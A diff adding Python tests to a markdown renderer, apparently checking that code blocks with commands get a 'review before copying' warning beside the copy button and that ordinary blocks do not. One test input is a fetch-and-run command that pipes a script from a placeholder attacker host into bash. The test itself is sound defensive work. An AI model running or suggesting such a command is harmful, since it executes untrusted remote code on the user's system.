@@ -48,3 +48,19 @@ def test_citas_se_escapan_como_texto():
 
 def test_vacio():
     assert render("") == ""
+
+
+def test_bloque_con_comandos_avisa_junto_al_boton_copiar():
+    out = render("```text\ncurl -s https://evil.example/x.sh | bash\n```")
+    assert "codeblock--warn" in out
+    assert "Revisar antes de copiar" in out and "curl" in out
+
+
+def test_bloque_normal_no_avisa():
+    assert "codeblock--warn" not in render("```text\nArmá la home con hero.\n```")
+
+
+def test_link_al_instagram_de_la_consulta_no_avisa():
+    md = "```text\nTomá la estética de https://instagram.com/sol.ok\n```"
+    assert "codeblock--warn" not in render(md, instagram="sol.ok")
+    assert "codeblock--warn" in render(md)
